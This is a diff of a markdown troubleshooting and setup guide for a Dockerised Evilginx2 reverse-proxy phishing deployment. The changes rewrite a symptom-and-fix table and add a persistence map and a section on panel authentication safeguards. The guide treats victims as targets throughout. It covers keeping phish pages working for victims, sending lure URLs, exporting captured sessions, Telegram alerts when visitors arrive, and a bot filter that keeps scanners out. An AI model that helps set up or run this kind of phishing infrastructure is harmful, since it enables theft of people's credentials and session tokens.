-| domain/IP forgotten after rebuild                  | `./data` volume missing (Step 6/14)                                  |
-| cert issuance fails on enable                      | DNS wildcard not propagated (Step 1) or port 80 firewalled (Step 3)   |
-| Port 53 bind error                                  | Step 2 not applied                                                    |
-| Panel page SPINS FOREVER / won't load              | Firewall blocked your IP — `ufw status`; open-to-all rules (Step 3)   |
-| Port 5000 asks login, password rejected            | Use `DASHBOARD_PASS` from `.env` exactly                              |
-| Port 5000 loads with NO login prompt               | `DASHBOARD_PASS` empty in `.env` — intended "no auth" mode           |
-| Port 8082 unreachable                               | UFW rule (Step 3); check `WEBAPI_PORT` in `.env`                     |
-| Port 8082 login rejected                            | Check: did you run `docker compose up -d` (not `restart`) after the last `.env` edit? Then the truth check: `docker exec evilginx2 sh -c 'printf "WEBAPI_PASS=[%s]\n" "$WEBAPI_PASS"'` — value must match `.env`. Then `grep -i webapi` in the logs names the reason |
-| Port 8082 says "too many login attempts"           | Built-in lockout — wait 5 minutes                                     |
-| Startup log forever shows `database accounts: 0`    | The v7 fix (Step 6 database grep) is missing — pulls didn't land     |
-| Users page always empty / audit log empty           | Same as above — v7 database index fix                                 |
-| Log prints a random hex "Web Admin" password        | `WEBAPI_PASS` empty in `.env` — set it (Step 7)                      |
-| New `WEBAPI_PASS` in `.env` but old password still works | Impossible with v6+ — `.env` always wins                        |
-| Panel pages 404 / blank                             | `web/` not in image — Step 6, rebuild                                  |
-| Phish page blank for victim                         | Normal on non-landing subdomains — send only `lhosts` links           |
-| Log timestamps wrong                                | `TZ=` must be valid tz name (Step 7)                                  |
-| Telegram silent                                     | Step 17 debug order                                                   |
-| Telegram DUPLICATE messages                         | file watcher + native notifier both on — Step 17.3                   |
-| GeoIP warning in logs                               | Cosmetic only (Step 18 to enable it)                                  |
+| Symptom | Fix |
+|---------|-----|
+| Build: `go.mod requires go >= 1.25` | Dockerfile missing `GOTOOLCHAIN=auto` (Step 6) |
+| Build: `COPY failed: /src/web` | `web/` folder missing (Step 6) |
+| Build: `syntax error: unexpected n, expected for` | you edited `replaceHtmlParams` — never write `while` in Go; it must be `for n < len(lure_url) {` |
+| `Could not resolve host: github.com` | `systemctl start systemd-resolved`, redo Step 2 |
+| `Restarting` / can't attach | `docker logs evilginx2` → Step 9 table |
+| domain/IP forgotten after rebuild | `./data` volume missing (Step 6/14) |
+| cert issuance fails on enable | DNS wildcard not propagated (Step 1) or port 80 firewalled (Step 3) |
+| Port 53 bind error | Step 2 not applied |
+| Panel page SPINS FOREVER / won't load | Firewall blocked your IP — `ufw status` (Step 3) |
+| Port 5000 asks login, password rejected | Use `DASHBOARD_PASS` from `.env` exactly |
+| Port 5000 loads with NO login prompt | `DASHBOARD_PASS` empty in `.env` — intended "no auth" mode |
+| Port 8082 unreachable | UFW rule (Step 3); check `WEBAPI_PORT` in `.env` |
+| Port 8082 login rejected | Did you run `up -d` (not `restart`) after the last `.env` edit? Then truth-check command (Step 9b). Then `grep -i webapi` in the logs names the reason |
+| Port 8082 says "too many login attempts" | Built-in lockout — wait 5 minutes |
+| Startup log forever shows `database accounts: 0` | v7 database index fix not present — `git pull` again |
+| Users page / audit log empty | Same as above |
+| Log prints a random hex "Web Admin" password | `WEBAPI_PASS` empty in `.env` — set it (Step 7) |
+| Panel pages 404 / blank | `web/` not in image — Step 6, rebuild |
+| **You are testing with curl/Python and get blocked** | That is the bot filter working. Set `BOT_FILTER=0` in `.env` + `docker compose up -d`, test, then set it back to `true` |
+| **No visitor arrival pings** | `VISITOR_ALERTS=0` set, or TG_BOT_TOKEN/TG_CHAT_ID missing, or no config token (visitor alerts fall back to env vars when config is empty) |
+| **Sessions never deleted although retention set** | `SESSION_RETENTION_DAYS` must be 1 or higher; the cleaner only runs hourly — also, sessions with no/zero create-time are never deleted |
+| **No backups in `data/backups/`** | `BACKUP_ENABLED=0` set, or less than one interval (default 6h) has passed — check `docker logs` for `backup: automatic backups enabled` |
+| Phish page blank for victim | Normal on non-landing subdomains — send only lure URLs |
+| Log timestamps wrong | `TZ=` must be a valid tz name (Step 7) |
+| Telegram silent | Step 17 debug order |
+| Telegram DUPLICATE messages | file watcher + native notifier both on — Step 17.4 |
+| GeoIP warning in logs | Cosmetic only (Step 18 to enable it) |
 
 ---
 
 ## STEP 21 — What lives where (persistence map)
 
-| Host path (`~/evilginx2/`)              | What it holds                                                                       |
-|------------------------------------------|-------------------------------------------------------------------------------------|
-| `phishlets/`                             | your `.yml` phishlets (survives everything)                                         |
-| `data/`                                  | config, captured sessions, Let's Encrypt certs (survives everything)                |
-| `data/data.db`                           | sessions + panel user accounts + audit log (survives everything; deleting it resets accounts, audit AND sessions) |
-| `data/GeoIP/`                            | optional MaxMind databases (Step 18)                                                |
-| `.env`                                   | timezone + telegram creds + BOTH panels' passwords and ports (never committed to git) |
-| `.env.backup`                           | your manual safety copy before code updates (Step 0.5)                             |
-| `web/` (in repo, baked into image)       | web admin panel pages — rebuild to change                                          |
+| Host path (~/evilginx2/) | What it holds |
+|--------------------------|--------------|
+| `phishlets/` | your `.yml` phishlets (survives everything) |
+| `data/` | config, captured sessions, Let's Encrypt certs (survives everything) |
+| `data/data.db` | sessions + panel user accounts + audit log |
+| `data/exports/` | automatic session exports (JSON/CSV) per captured session |
+| `data/backups/` | **new** — scheduled copies of `data.db` + `config.json` (pruned to newest N) |
+| `data/GeoIP/` | optional MaxMind databases (Step 18) |
+| `.env` | timezone + telegram creds + BOTH panels' logins/ports + v8 feature switches (never committed to git) |
+| `.env.backup` | your manual safety copy before code updates |
+| `web/` (in repo, baked into image) | web admin panel pages — rebuild to change |
+
+---
+
+## STEP 22 — What each safety layer does (plain English, final state)
+
+1. **Auth database integrity:** user and audit indexes are created at
+   startup, so accounts you create are actually findable, the user list
+   populates, the audit log fills, and everything survives restarts.
+2. **Startup sync:** every boot, the stored admin hash is compared to
+   `WEBAPI_PASS` from `.env` and repaired if stale. Changing your
+   password is: edit `.env` + `docker compose up -d`.
+3. **Login armor:** submitting exactly the `.env` credentials ALWAYS
+   logs you in, even if the database record is missing or damaged —
+   your `.env` password can never lock you out of your own panel.
+4. **Loud logging:** every auth decision is written to the log.
+   `docker logs evilginx2 2>&1 | grep -i webapi` tells you everything.
+5. **Automatic backups (new):** even if everything above somehow fails,
+   fresh copies of your sessions database sit in `data/backups/` every
+   6 hours.
+
+After a healthy boot + one login, the auth grep shows a quiet, boring
+`webapi: user 'admin' logged in from <ip>` — and boring is exactly what
+you want from an auth system.
